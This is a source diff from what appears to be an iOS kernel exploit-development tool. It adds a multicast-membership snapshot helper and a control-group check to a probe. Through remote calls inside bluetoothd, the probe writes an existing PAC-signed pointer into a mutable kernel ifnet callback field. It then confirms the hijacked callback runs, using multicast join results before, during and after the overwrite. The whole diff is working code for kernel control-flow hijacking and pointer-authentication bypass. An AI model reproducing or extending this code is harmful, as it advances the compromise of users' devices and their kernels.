@@ -3589,6 +3589,110 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeChosenCallback(
 #endif
 }
 
+static NSDictionary<NSString *, id> *
+CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+    uint16_t ifindex, uint32_t groupNetworkOrder)
+{
+    /* route.h is private in the device SDK. These constants are pinned
+     * to the checked XNU 12377.1.9 routing-message ABI. */
+    enum { CND_RTM_IFINFO2 = 0x12, CND_RTM_NEWMADDR2 = 0x13,
+           CND_RTAX_IFA = 5, CND_RTAX_MAX = 8 };
+    NSMutableDictionary<NSString *, id> *result =
+        [@{@"readOnly": @YES, @"snapshotComplete": @NO,
+           @"targetGroupPresent": @NO, @"targetIfIndex": @(ifindex),
+           @"targetGroupNetworkOrder":
+               [NSString stringWithFormat:@"0x%08x", ntohl(groupNetworkOrder)]}
+            mutableCopy];
+    int mib[6] = {CTL_NET, PF_ROUTE, 0, AF_INET, NET_RT_IFLIST2, ifindex};
+    size_t length = 0;
+    if (sysctl(mib, 6, NULL, &length, NULL, 0) != 0) {
+        result[@"sysctlErrno"] = @(errno);
+        return result;
+    }
+    result[@"sysctlErrno"] = @0;
+    result[@"snapshotBytes"] = @(length);
+    if (length == 0 || length > (1U << 20)) {
+        result[@"snapshotFailure"] = @"size-out-of-bounds";
+        return result;
+    }
+    uint8_t *buffer = malloc(length);
+    if (buffer == NULL) {
+        result[@"sysctlErrno"] = @(ENOMEM);
+        return result;
+    }
+    BOOL complete = sysctl(mib, 6, buffer, &length, NULL, 0) == 0;
+    result[@"sysctlErrno"] = @(complete ? 0 : errno);
+    NSUInteger matches = 0;
+    BOOL interfaceSeen = NO;
+    size_t offset = 0;
+    while (complete && offset < length) {
+        if (length - offset < 4) {
+            complete = NO;
+            break;
+        }
+        uint16_t messageLength = 0;
+        memcpy(&messageLength, buffer + offset, sizeof(messageLength));
+        uint8_t messageType = buffer[offset + 3];
+        if (messageLength < 4 || messageLength > length - offset) {
+            complete = NO;
+            break;
+        }
+        if (messageType == CND_RTM_IFINFO2) {
+            if (messageLength < sizeof(struct if_msghdr2)) {
+                complete = NO;
+                break;
+            }
+            const struct if_msghdr2 *ifinfo =
+                (const struct if_msghdr2 *)(const void *)(buffer + offset);
+            interfaceSeen |= ifinfo->ifm_index == ifindex;
+        } else if (messageType == CND_RTM_NEWMADDR2) {
+            if (messageLength < sizeof(struct ifma_msghdr2)) {
+                complete = NO;
+                break;
+            }
+            const struct ifma_msghdr2 *ifma =
+                (const struct ifma_msghdr2 *)(const void *)(buffer + offset);
+            size_t cursor = sizeof(*ifma);
+            for (int index = 0; index < CND_RTAX_MAX; index++) {
+                if ((ifma->ifmam_addrs & (1 << index)) == 0) continue;
+                if (cursor + 2 > messageLength) {
+                    complete = NO;
+                    break;
+                }
+                const struct sockaddr *address =
+                    (const struct sockaddr *)(const void *)(buffer + offset + cursor);
+                size_t addressLength = address->sa_len;
+                size_t alignedLength = (addressLength + 3U) & ~3U;
+                if (addressLength < 2 || alignedLength > messageLength - cursor) {
+                    complete = NO;
+                    break;
+                }
+                if (ifma->ifmam_index == ifindex && index == CND_RTAX_IFA &&
+                    address->sa_family == AF_INET &&
+                    addressLength >= sizeof(struct sockaddr_in)) {
+                    const struct sockaddr_in *inet =
+                        (const struct sockaddr_in *)(const void *)address;
+                    if (inet->sin_addr.s_addr == groupNetworkOrder) {
+                        matches++;
+                        result[@"targetGroupRefcount"] =
+                            @(ifma->ifmam_refcount);
+                    }
+                }
+                cursor += alignedLength;
+            }
+            if (!complete) break;
+        }
+        offset += messageLength;
+    }
+    free(buffer);
+    result[@"interfaceSeen"] = @(interfaceSeen);
+    result[@"snapshotComplete"] =
+        @(complete && offset == length && interfaceSeen);
+    result[@"targetGroupMatchCount"] = @(matches);
+    result[@"targetGroupPresent"] = @(matches != 0);
+    return result;
+}
+
 static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     uint64_t remoteScratch, uint64_t expectedRegistryID,
     NSString *expectedBSDName, uint32_t nonce, pid_t callerPID,
@@ -3602,7 +3706,7 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     _Static_assert(
         CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET +
                 sizeof(struct group_req) <= CND_BT_SELECTOR_PAYLOAD_OFFSET,
-        "schema-12 request must not overlap serialized properties");
+        "selector multicast request must not overlap serialized properties");
 
     CND_SCHEMA12_SET("callbackConsumptionAttempted", @YES);
     CND_SCHEMA12_SET("callbackConsumptionRunsInsideTarget", @YES);
@@ -3618,7 +3722,7 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     CND_SCHEMA12_SET("callbackConsumptionStaticPath",
         @"inp_join_group -> in_getmulti -> if_addmulti -> dlil_resolve_multi -> if_check_multi");
     CND_SCHEMA12_SET("callbackConsumptionClaimBoundary",
-        @"One identical valid AF_INET group_req on one exact ifindex returns EAFNOSUPPORT with the stock signed callback, succeeds only while the mutable ifnet callback field contains an existing IA/0xe4fe/no-address-diversity signed donor, and returns EAFNOSUPPORT again after exact restoration. This is one fixed-ABI chosen-existing-PC canary, not chosen registers, general kcall, RX admission, or a PAC oracle.");
+        @"Two distinct valid AF_INET groups on one exact ifindex are checked absent in the interface multicast list and rejected by the stock callback. One group succeeds while the mutable callback field contains the existing signed donor; the untouched control group must return EAFNOSUPPORT after exact restoration. Each group's request bytes remain identical across its own phases. This is one fixed-ABI chosen-existing-PC canary, not chosen registers, general kcall, RX admission, or a PAC oracle.");
     CND_SCHEMA12_SET("callbackConsumptionExpectedBaselineErrno",
         @(EAFNOSUPPORT));
     CND_SCHEMA12_SET("callbackConsumptionExpectedBaselineErrnoName",
@@ -3707,20 +3811,46 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     uint32_t multicastHostAddress = UINT32_C(0xeffe0000) |
         (nonce & UINT32_C(0x0000ffff));
     group->sin_addr.s_addr = htonl(multicastHostAddress);
+    struct group_req controlRequest = request;
+    uint32_t controlHostAddress = multicastHostAddress ^ UINT32_C(0x00008000);
+    struct sockaddr_in *controlGroup =
+        (struct sockaddr_in *)(void *)&controlRequest.gr_group;
+    controlGroup->sin_addr.s_addr = htonl(controlHostAddress);
     uint64_t requestAddress = remoteScratch +
         CND_BT_SELECTOR_INDEX_MULTICAST_REQUEST_OFFSET;
     BOOL requestShapeExact = remoteScratch != 0 &&
         remoteScratch != UINT64_MAX && expectedRegistryID != 0 &&
-        IN_MULTICAST(multicastHostAddress);
+        IN_MULTICAST(multicastHostAddress) &&
+        IN_MULTICAST(controlHostAddress) &&
+        controlHostAddress != multicastHostAddress &&
+        memcmp(&request, &controlRequest, sizeof(request)) != 0;
     CND_SCHEMA12_SET("callbackConsumptionRequestAddress",
         CNDPhysicalBluetoothBrokerHex(requestAddress));
     CND_SCHEMA12_SET("callbackConsumptionRequestLength",
         @(sizeof(request)));
     CND_SCHEMA12_SET("callbackConsumptionGroupHostOrder",
         ([NSString stringWithFormat:@"0x%08x", multicastHostAddress]));
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupHostOrder",
+        ([NSString stringWithFormat:@"0x%08x", controlHostAddress]));
     CND_SCHEMA12_SET("callbackConsumptionRequestShapeExact",
         @(requestShapeExact));
-    CND_SCHEMA12_SET("callbackConsumptionIdenticalRequestEveryPhase", @YES);
+    CND_SCHEMA12_SET("callbackConsumptionIdenticalRequestEveryPhase", @NO);
+    CND_SCHEMA12_SET("callbackConsumptionEachGroupRequestStable", @YES);
+
+    NSDictionary<NSString *, id> *armedGroupBefore = requestShapeExact &&
+        indexIdentityExact ? CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+            ifnetIndex, group->sin_addr.s_addr) : @{};
+    NSDictionary<NSString *, id> *controlGroupBefore = requestShapeExact &&
+        indexIdentityExact ? CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+            ifnetIndex, controlGroup->sin_addr.s_addr) : @{};
+    BOOL groupsFreshBefore =
+        [armedGroupBefore[@"snapshotComplete"] boolValue] &&
+        ![armedGroupBefore[@"targetGroupPresent"] boolValue] &&
+        [controlGroupBefore[@"snapshotComplete"] boolValue] &&
+        ![controlGroupBefore[@"targetGroupPresent"] boolValue];
+    CND_SCHEMA12_SET("callbackConsumptionArmedGroupBefore", armedGroupBefore);
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupBefore", controlGroupBefore);
+    CND_SCHEMA12_SET("callbackConsumptionGroupsFreshBefore", @(groupsFreshBefore));
 
     uint64_t errnoAddress = requestShapeExact && beforeObservationExact &&
         indexIdentityExact ? do_remote_call_stable(
@@ -3757,7 +3887,8 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
         @(socketOpened));
 
     BOOL preparationPassed = beforeObservationExact && indexIdentityExact &&
-        requestShapeExact && errnoAddressResolved && socketOpened;
+        requestShapeExact && groupsFreshBefore && errnoAddressResolved &&
+        socketOpened;
     CND_SCHEMA12_SET("callbackConsumptionPreparationPassed",
         @(preparationPassed));
 
@@ -3787,7 +3918,36 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     CND_SCHEMA12_SET("callbackConsumptionBaselineMembershipAbsent",
         @(baselineMembershipAbsent));
 
+    int controlBaselineResult = -1;
+    int controlBaselineErrno = 0;
+    BOOL controlBaselineCall = baselineMembershipAbsent &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            requestAddress, sizeof(controlRequest), errnoAddress,
+            @"callbackConsumptionControlBaselineJoin", report,
+            &controlRequest, &controlBaselineResult, &controlBaselineErrno);
+    BOOL controlBaselineExact = controlBaselineCall &&
+        controlBaselineResult == -1 &&
+        controlBaselineErrno == EAFNOSUPPORT;
+    CND_SCHEMA12_SET("callbackConsumptionControlBaselineExact",
+        @(controlBaselineExact));
+    int controlBaselineLeaveResult = -1;
+    int controlBaselineLeaveErrno = 0;
+    BOOL controlBaselineLeaveCall = controlBaselineExact &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(controlRequest), errnoAddress,
+            @"callbackConsumptionControlBaselineLeave", report,
+            &controlRequest, &controlBaselineLeaveResult,
+            &controlBaselineLeaveErrno);
+    BOOL controlBaselineMembershipAbsent = controlBaselineLeaveCall &&
+        controlBaselineLeaveResult == -1 &&
+        controlBaselineLeaveErrno == EADDRNOTAVAIL;
+    CND_SCHEMA12_SET("callbackConsumptionControlBaselineMembershipAbsent",
+        @(controlBaselineMembershipAbsent));
+
     BOOL donorArmed = baselineExact && baselineMembershipAbsent &&
+        controlBaselineExact && controlBaselineMembershipAbsent &&
         CNDPhysicalBluetoothSelectorArmSignedDonorCanary(canary, report);
     CND_SCHEMA12_SET("callbackConsumptionCallbackFieldWriteAttempted",
         @(canary && canary->writeAttempted));
@@ -3847,15 +4007,37 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
     CND_SCHEMA12_SET("callbackFieldRestoredBeforePostObservation",
         @(immediateRestored));
 
+    NSDictionary<NSString *, id> *armedGroupAfterLeave = immediateRestored &&
+        armedMembershipAbsent ?
+            CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+                ifnetIndex, group->sin_addr.s_addr) : @{};
+    NSDictionary<NSString *, id> *controlGroupBeforeRestoredJoin =
+        immediateRestored && armedMembershipAbsent ?
+            CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+                ifnetIndex, controlGroup->sin_addr.s_addr) : @{};
+    BOOL controlGroupStillFresh =
+        [controlGroupBeforeRestoredJoin[@"snapshotComplete"] boolValue] &&
+        ![controlGroupBeforeRestoredJoin[@"targetGroupPresent"] boolValue];
+    BOOL armedGroupAfterLeaveObserved =
+        [armedGroupAfterLeave[@"snapshotComplete"] boolValue];
+    CND_SCHEMA12_SET("callbackConsumptionArmedGroupAfterLeave",
+        armedGroupAfterLeave);
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupBeforeRestoredJoin",
+        controlGroupBeforeRestoredJoin);
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupStillFresh",
+        @(controlGroupStillFresh));
+    CND_SCHEMA12_SET("callbackConsumptionArmedGroupAfterLeaveObserved",
+        @(armedGroupAfterLeaveObserved));
+
     int postRestoreResult = -1;
     int postRestoreErrno = 0;
-    BOOL postRestoreCall = immediateRestored &&
+    BOOL postRestoreCall = immediateRestored && controlGroupStillFresh &&
         remote_call_current_success() &&
         CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
             socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
-            requestAddress, sizeof(request), errnoAddress,
+            requestAddress, sizeof(controlRequest), errnoAddress,
             @"callbackConsumptionPostRestoreJoin", report,
-            &request, &postRestoreResult, &postRestoreErrno);
+            &controlRequest, &postRestoreResult, &postRestoreErrno);
     BOOL postRestoreExact = postRestoreCall && postRestoreResult == -1 &&
         postRestoreErrno == EAFNOSUPPORT;
     CND_SCHEMA12_SET("callbackConsumptionPostRestoreExact",
@@ -3863,18 +4045,48 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
 
     int postRestoreLeaveResult = -1;
     int postRestoreLeaveErrno = 0;
-    BOOL postRestoreLeaveCall = postRestoreExact &&
+    BOOL postRestoreLeaveCall = postRestoreCall &&
+        (postRestoreExact || postRestoreResult == 0) &&
         remote_call_current_success() &&
         CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
             socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
-            requestAddress, sizeof(request), errnoAddress,
+            requestAddress, sizeof(controlRequest), errnoAddress,
             @"callbackConsumptionPostRestoreLeave", report,
-            &request, &postRestoreLeaveResult, &postRestoreLeaveErrno);
-    BOOL postRestoreMembershipAbsent = postRestoreLeaveCall &&
+            &controlRequest, &postRestoreLeaveResult, &postRestoreLeaveErrno);
+    BOOL postRestoreUnexpectedJoinRemoved = postRestoreCall &&
+        postRestoreResult == 0 && postRestoreLeaveCall &&
+        postRestoreLeaveResult == 0 && postRestoreLeaveErrno == 0;
+    CND_SCHEMA12_SET("callbackConsumptionPostRestoreUnexpectedJoinRemoved",
+        @(postRestoreUnexpectedJoinRemoved));
+    int postRestoreAbsenceResult = -1;
+    int postRestoreAbsenceErrno = 0;
+    BOOL postRestoreAbsenceCall = postRestoreUnexpectedJoinRemoved &&
+        remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(controlRequest), errnoAddress,
+            @"callbackConsumptionPostRestoreAbsence", report,
+            &controlRequest, &postRestoreAbsenceResult,
+            &postRestoreAbsenceErrno);
+    BOOL postRestoreMembershipAbsent = (postRestoreExact &&
+        postRestoreLeaveCall &&
         postRestoreLeaveResult == -1 &&
-        postRestoreLeaveErrno == EADDRNOTAVAIL;
+        postRestoreLeaveErrno == EADDRNOTAVAIL) ||
+        (postRestoreAbsenceCall && postRestoreAbsenceResult == -1 &&
+        postRestoreAbsenceErrno == EADDRNOTAVAIL);
     CND_SCHEMA12_SET("callbackConsumptionPostRestoreMembershipAbsent",
         @(postRestoreMembershipAbsent));
+
+    NSDictionary<NSString *, id> *controlGroupAfter = immediateRestored &&
+        postRestoreMembershipAbsent ?
+            CNDPhysicalBluetoothSelectorMulticastGroupSnapshot(
+                ifnetIndex, controlGroup->sin_addr.s_addr) : @{};
+    BOOL controlGroupInterfaceAbsentAfter =
+        [controlGroupAfter[@"snapshotComplete"] boolValue] &&
+        ![controlGroupAfter[@"targetGroupPresent"] boolValue];
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupAfter", controlGroupAfter);
+    CND_SCHEMA12_SET("callbackConsumptionControlGroupInterfaceAbsentAfter",
+        @(controlGroupInterfaceAbsentAfter));
 
     if (lifecycleTimeline != nil) {
         [lifecycleTimeline addObject:
@@ -3968,15 +4180,20 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
             boolValue] ||
         [postObservation[@"createdInterfaceObservationServiceReleased"]
             boolValue];
-    BOOL membershipCleanupComplete = !armedResultExact ||
-        armedMembershipAbsent || socketClosed;
+    BOOL membershipCleanupComplete =
+        (!armedResultExact || armedMembershipAbsent || socketClosed) &&
+        (!(postRestoreCall && postRestoreResult == 0) ||
+            postRestoreMembershipAbsent || socketClosed);
     BOOL cleanupComplete = immediateRestored &&
         membershipCleanupComplete && (!socketOpened || socketClosed) &&
         postObservationCleanupComplete;
     BOOL consumptionProved = preparationPassed && baselineExact &&
-        baselineMembershipAbsent && donorArmed && armedResultExact &&
+        baselineMembershipAbsent && controlBaselineExact &&
+        controlBaselineMembershipAbsent && donorArmed && armedResultExact &&
         armedLeaveExact && armedMembershipAbsent && immediateRestored &&
-        postRestoreExact && postRestoreMembershipAbsent &&
+        armedGroupAfterLeaveObserved && controlGroupStillFresh &&
+        postRestoreExact &&
+        postRestoreMembershipAbsent && controlGroupInterfaceAbsentAfter &&
         indexIdentityStable && socketClosed && postObserved &&
         ifnetStable && fieldStable && rawStable && targetStable &&
         donorGuardsStable && cleanupComplete;
@@ -4063,10 +4280,10 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     NSData *macData = [NSData dataWithBytes:mac length:sizeof(mac)];
     NSMutableDictionary<NSString *, id> *report = [@{
         @"schema": @CND_BT_SELECTOR_SCHEMA,
-        @"schemaVersion": @12,
+        @"schemaVersion": @13,
         @"evidenceClass": @"implemented",
         @"claimScope":
-            @"bounded bluetoothd selector-0 stock interface creation, exact existing IA/0xe4fe signed-donor transplant into one mutable ifnet callback field, identical AF_INET EAFNOSUPPORT/success/EAFNOSUPPORT discriminator, exact field restoration, and connection-close teardown only",
+            @"bounded bluetoothd selector-0 stock interface creation, exact existing IA/0xe4fe signed-donor transplant into one mutable ifnet callback field, fresh-group AF_INET stock rejection/armed success/restored stock rejection discriminator, exact field restoration, and connection-close teardown only",
         @"productType": CNDPhysicalBluetoothBrokerSysctlString("hw.machine"),
         @"productBuildVersion": CNDPhysicalBluetoothBrokerSysctlString(
             "kern.osversion"),
@@ -4852,7 +5069,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @12,
+            @"schemaVersion": @13,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
